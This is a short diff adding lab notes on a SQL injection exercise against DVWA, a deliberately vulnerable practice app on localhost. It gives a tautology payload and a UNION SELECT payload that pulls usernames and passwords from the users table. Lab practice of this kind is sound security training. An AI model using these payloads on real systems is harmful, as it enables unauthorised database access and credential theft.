@@ -1,0 +1,14 @@
+# SQL Injection Attack (DVWA)
+
+Target URL:
+http://localhost/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit
+
+Payload:
+' OR '1'='1
+
+Output:
+Extracted usernames and passwords from database.
+
+Advanced Payload:
+' UNION SELECT user,password FROM users -- -
+
